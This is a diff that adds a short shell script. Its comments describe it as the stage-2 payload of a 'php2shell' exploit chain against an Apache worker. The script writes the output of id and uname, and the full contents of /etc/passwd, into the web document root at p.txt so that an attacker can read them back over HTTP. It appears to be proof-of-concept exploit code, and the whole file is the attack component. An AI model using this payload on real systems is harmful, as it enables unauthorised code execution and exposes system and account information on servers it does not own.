@@ -1,0 +1,10 @@
+#!/bin/sh
+# Payload fetched by the php2shell bootstrap (stage 2 of the 14-byte chain).
+#
+# It lands in /tmp/index.html inside the Apache worker and is executed by
+# `sh /tmp/index*` as www-data. The worker runs with systemd's PrivateTmp=yes,
+# so its /tmp is invisible to everything else on the host -- the proof has to be
+# written into the document root, where the attacker reads it back over HTTP.
+id > /var/www/html/p.txt
+uname -a >> /var/www/html/p.txt
+cat /etc/passwd >> /var/www/html/p.txt
